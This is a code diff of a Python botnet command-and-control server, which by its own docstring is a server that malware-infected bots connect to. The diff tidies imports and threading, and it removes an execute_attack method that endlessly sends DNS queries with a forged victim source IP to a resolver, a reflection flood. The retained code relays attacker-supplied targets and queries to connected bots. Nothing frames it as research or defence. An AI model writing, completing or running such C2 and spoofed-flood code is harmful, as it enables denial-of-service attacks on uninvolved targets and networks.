@@ -4,9 +4,7 @@ The "bots" which are infected with the malware will also connect to this server 
 """
 
 import socket
-from scapy.all import *
 import threading
-import sys
 
 class Server:
     
@@ -19,7 +17,7 @@ class Server:
         self.host = host
         self.hack_port = hack_port
         self.bot_port = bot_port
-        self.botnet_thread = Thread(target=self.botnetConn)
+        self.botnet_thread = threading.Thread(target=self.botnetConn)
         self.botnet_thread.start()
         self.botnet_socket = None
         self.botnets = []
@@ -56,16 +54,6 @@ class Server:
             self.query = soc.recv(1024)
 
             self.send_to_bots()
-
-
-    def execute_attack(zelf, target_IP, resolver, query):
-            while True:
-                packet = IP(src=target_IP.decode(), dst=resolver.decode()) / \
-                        UDP(dport=(53)) / \
-                        DNS(qd=DNSQR(qname=query.decode()))
-
-                send(packet, verbose=True)
-
 
     def isIPv4(self, ip: bytes) -> bool:
         try:
